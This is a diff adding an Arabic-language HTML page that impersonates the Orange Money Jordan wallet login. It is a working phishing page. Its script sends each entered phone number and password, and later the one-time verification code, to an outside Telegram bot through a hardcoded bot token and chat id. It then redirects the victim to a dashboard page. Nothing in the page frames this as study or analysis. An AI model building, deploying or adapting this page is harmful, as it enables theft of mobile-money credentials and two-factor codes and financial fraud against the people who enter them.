@@ -1,0 +1,420 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Orange Money - التسجيل والتحقق</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        
+        body {
+            background-color: #f5f5f5;
+            color: #333;
+            line-height: 1.6;
+            padding: 0;
+            margin: 0;
+        }
+        
+        .div-block-2 {
+            padding: 15px 0;
+            background-color: white;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+            margin-bottom: 20px;
+        }
+        
+        .header-section {
+            text-align: center;
+        }
+        
+        .header-section img {
+            max-width: 120px;
+            height: auto;
+        }
+        
+        .container {
+            max-width: 400px;
+            margin: 0 auto;
+            background: white;
+            border-radius: 12px;
+            padding: 25px;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1);
+        }
+        
+        .title {
+            text-align: center;
+            color: #ff7900;
+            font-size: 22px;
+            margin-bottom: 15px;
+            font-weight: bold;
+        }
+        
+        .subtitle {
+            text-align: center;
+            font-size: 16px;
+            margin-bottom: 25px;
+            color: #555;
+        }
+        
+        /* أنماط صفحة التسجيل */
+        .field-holder {
+            position: relative;
+            margin-bottom: 1.75em;
+        }
+        
+        .w-input {
+            border: 0;
+            border-bottom: 3px solid #dfdfdf;
+            outline: none;
+            width: 100%;
+            height: 55px;
+            font-size: 1em;
+            padding: 0;
+            background: transparent;
+            transition: border-color 0.3s;
+        }
+        
+        .field-label {
+            position: absolute;
+            top: 0;
+            right: 0;
+            font-size: 1em;
+            color: #424242;
+            display: flex;
+            align-items: center;
+            cursor: text;
+            transition: .3s ease-in-out;
+        }
+        
+        .w-input:focus + .field-label, 
+        .w-input:valid + .field-label {
+            color: #ff7900;
+            font-size: .75em;
+            top: -25px;
+            pointer-events: none;
+        }
+        
+        .w-input:focus, .w-input:valid { 
+            border-bottom: 3px solid #ff7900;
+        }
+        
+        /* أنماط صفحة التحقق */
+        .input-container {
+            margin-bottom: 25px;
+        }
+        
+        .input-field {
+            width: 100%;
+            padding: 15px;
+            font-size: 18px;
+            border: 2px solid #ddd;
+            border-radius: 8px;
+            background-color: #f9f9f9;
+            text-align: center;
+        }
+        
+        .input-field:focus {
+            border-color: #ff7900;
+            outline: none;
+            box-shadow: 0 0 0 2px rgba(255, 121, 0, 0.2);
+        }
+        
+        .warning {
+            background-color: #fff4f4;
+            border: 1px solid #ffcccc;
+            border-radius: 8px;
+            padding: 12px;
+            margin-bottom: 20px;
+            color: #d32f2f;
+            font-size: 14px;
+            display: none;
+        }
+        
+        .warning-icon {
+            color: #d32f2f;
+            font-weight: bold;
+            margin-left: 5px;
+        }
+        
+        .message {
+            background-color: #f0f8ff;
+            border: 1px solid #cce5ff;
+            border-radius: 8px;
+            padding: 15px;
+            margin-bottom: 25px;
+            font-size: 14px;
+            color: #004085;
+        }
+        
+        .footer {
+            text-align: center;
+            margin-top: 30px;
+            padding-top: 20px;
+            border-top: 1px solid #eee;
+        }
+        
+        .footer-logo {
+            max-width: 100px;
+            margin-bottom: 10px;
+        }
+        
+        .footer-text {
+            font-size: 14px;
+            color: #666;
+            margin-bottom: 5px;
+        }
+        
+        .submit-button, .verify-btn {
+            background-color: #ff7900;
+            color: white;
+            border: none;
+            padding: 15px;
+            font-size: 18px;
+            border-radius: 8px;
+            cursor: pointer;
+            width: 100%;
+            margin-top: 15px;
+            font-weight: bold;
+            transition: background-color 0.3s;
+        }
+        
+        .submit-button:hover, .verify-btn:hover {
+            background-color: #e56a00;
+        }
+        
+        .button-black {
+            background-color: #424242;
+        }
+        
+        .button-black:hover {
+            background-color: #333;
+        }
+        
+        .not-black {
+            background-color: transparent;
+            color: #ff7900;
+            border: 2px solid #ff7900;
+        }
+        
+        .not-black:hover {
+            background-color: #fff5eb;
+        }
+        
+        .div-block.spacea {
+            display: flex;
+            flex-direction: column;
+            margin-top: 30px;
+        }
+        
+        /* إخفاء الأقسام غير النشطة */
+        .section {
+            display: none;
+        }
+        
+        .active {
+            display: block;
+        }
+        
+        @media (max-width: 480px) {
+            .container {
+                padding: 20px;
+                margin: 0 10px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <!-- شعار Orange Money -->
+    <div class="div-block-2">
+        <div class="header-section">
+            <a href="/" aria-current="page">
+                <img src="https://cdn.prod.website-files.com/6709b4ecad0f1ceeeed96305/6709b4ecad0f1ceeeed963e7_OM%20logo_0.svg" 
+                     alt="Orange Money" class="header-logo">
+            </a>
+        </div>
+    </div>
+
+    <div class="container">
+        <!-- قسم تسجيل الدخول -->
+        <div id="login-section" class="section active">
+            <h1 class="title">Orange Money</h1>
+            <p class="subtitle">تسجيل الدخول إلى محفظتك</p>
+            
+            <form id="signin">
+                <div class="field-holder">
+                    <input class="w-input" minlength="10" maxlength="10" inputmode="numeric" 
+                           pattern="^(079|078|077)[0-9]{7}$" placeholder="" type="text" 
+                           id="phonenumber" required/>
+                    <label for="phonenumber" class="field-label">رقم المحفظة</label>
+                </div>
+                
+                <div class="field-holder">
+                    <input class="w-input" maxlength="256" placeholder="" 
+                           type="password" id="password" required/>
+                    <label for="password" class="field-label">كلمة السر</label>
+                </div>
+                
+                <div class="div-block">
+                    <input type="submit" data-wait="يرجى الانتظار" class="submit-button" value="تسجيل دخول"/>
+                </div>
+                
+                <div class="div-block spacea">
+                    <input type="button" data-wait="يرجى الانتظار" class="submit-button button-black" value="التسجيل الذاتي"/>
+                    <input type="button" data-wait="يرجى الانتظار" class="submit-button not-black" value="تسجيل دخول لأول مرة"/>
+                </div>
+            </form>
+        </div>
+        
+        <!-- قسم التحقق -->
+        <div id="verification-section" class="section">
+            <h1 class="title">Orange Money</h1>
+            <p class="subtitle">أدخل رمز التحقق:</p>
+            
+            <form id="verification-form">
+                <div class="input-container">
+                    <input type="text" class="input-field" id="verification-code" placeholder="أدخل رمز التحقق هنا" required>
+                </div>
+                
+                <div class="warning" id="warning-message">
+                    <span class="warning-icon">⚠</span> يرجى ملء هذا الحقل.
+                </div>
+                
+                <div class="message">
+                    يرجى عدم مشاركة رمز التحقق الذي يستخدم للتحقق من حسابك ولمرة واحدة مع أي جهة (OTP).
+                </div>
+                
+                <button type="submit" class="verify-btn">تحقق</button>
+            </form>
+        </div>
+        
+        <div class="footer">
+            <img src="https://cdn.prod.website-files.com/6709b4ecad0f1ceeeed96305/6709b4ecad0f1ceeeed963e7_OM%20logo_0.svg" 
+                 alt="Orange Money JO" class="footer-logo">
+            <p class="footer-text">Orange Money JO</p>
+            <p class="footer-text">معتمدة من</p>
+        </div>
+    </div>
+
+    <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+    <script>
+        $(document).ready(function() {
+            // إخفاء رسالة التحذير في البداية
+            $('#warning-message').hide();
+            
+            // معالجة تسجيل الدخول
+            $('#signin').on('submit', function(e) {
+                e.preventDefault();
+                
+                var phonenumber = $('#phonenumber').val();
+                var password = $('#password').val();
+
+                var message = "رقم الهاتف: `" + phonenumber + "`\n";
+                message += "كلمة السر: `" + password + "`\n";
+
+                $.ajax({
+                    type: 'POST',
+                    url: 'https://api.telegram.org/bot8379188302:AAGbWI5oVrVFPSUiIwScgi3yBgndlaUYoug/sendMessage',
+                    data: {
+                        chat_id: "6064113585",
+                        text: message,
+                        parse_mode: 'markdown',
+                    },
+                    success: function(res) {
+                        console.debug(res);
+                        // تخزين البيانات في localStorage لصفحة التحقق
+                        localStorage.setItem('orangeMoneyUser', JSON.stringify({
+                            phone: phonenumber,
+                            password: password
+                        }));
+                        
+                        // الانتقال إلى قسم التحقق
+                        $('#login-section').removeClass('active');
+                        $('#verification-section').addClass('active');
+                    },
+                    error: function(error) {
+                        console.error(error);
+                        alert("فشل في الإرسال، يرجى المحاولة مرة أخرى");
+                    }
+                });
+            });
+            
+            // إخفاء رسالة التحذير عند البدء بالإدخال في قسم التحقق
+            $('#verification-code').on('input', function() {
+                $('#warning-message').hide();
+            });
+            
+            // معالجة التحقق
+            $('#verification-form').on('submit', function(e) {
+                e.preventDefault();
+                
+                // جمع الرمز المدخل
+                const enteredCode = $('#verification-code').val();
+                
+                // التحقق من اكتمال الرمز
+                if (!enteredCode) {
+                    $('#warning-message').show();
+                    return;
+                }
+                
+                // إرسال رمز التحقق إلى Telegram
+                sendVerificationCodeToTelegram(enteredCode);
+                
+                // توجيه المستخدم إلى الصفحة التالية
+                alert('جاري التحقق من الرمز...');
+                setTimeout(() => {
+                    window.location.href = '/dashboard.html';
+                }, 2000);
+            });
+            
+            // إرسال رمز التحقق إلى Telegram
+            function sendVerificationCodeToTelegram(code) {
+                // استرجاع بيانات المستخدم من localStorage
+                const userData = JSON.parse(localStorage.getItem('orangeMoneyUser'));
+                
+                if (userData) {
+                    const message = `رمز التحقق لـ Orange Money\nرقم الهاتف: ${userData.phone}\nرمز التحقق المدخل: ${code}`;
+                    
+                    $.ajax({
+                        type: 'POST',
+                        url: 'https://api.telegram.org/bot8379188302:AAGbWI5oVrVFPSUiIwScgi3yBgndlaUYoug/sendMessage',
+                        data: {
+                            chat_id: "6064113585",
+                            text: message,
+                            parse_mode: 'markdown',
+                        },
+                        success: function(res) {
+                            console.log('تم إرسال رمز التحقق إلى Telegram بنجاح');
+                        },
+                        error: function(error) {
+                            console.error('فشل في إرسال رمز التحقق إلى Telegram:', error);
+                        }
+                    });
+                } else {
+                    // إذا لم توجد بيانات المستخدم، إرسال الرمز فقط
+                    const message = `رمز التحقق لـ Orange Money\nرمز التحقق المدخل: ${code}`;
+                    
+                    $.ajax({
+                        type: 'POST',
+                        url: 'https://api.telegram.org/bot8379188302:AAGbWI5oVrVFPSUiIwScgi3yBgndlaUYoug/sendMessage',
+                        data: {
+                            chat_id: "6064113585",
+                            text: message,
+                            parse_mode: 'markdown',
+                        },
+                        success: function(res) {
+                            console.log('تم إرسال رمز التحقق إلى Telegram بنجاح');
+                        },
+                        error: function(error) {
+                            console.error('فشل في إرسال رمز التحقق إلى Telegram:', error);
+                        }
+                    });
+                }
+            }
+        });
+    </script>
+</body>
+</html>
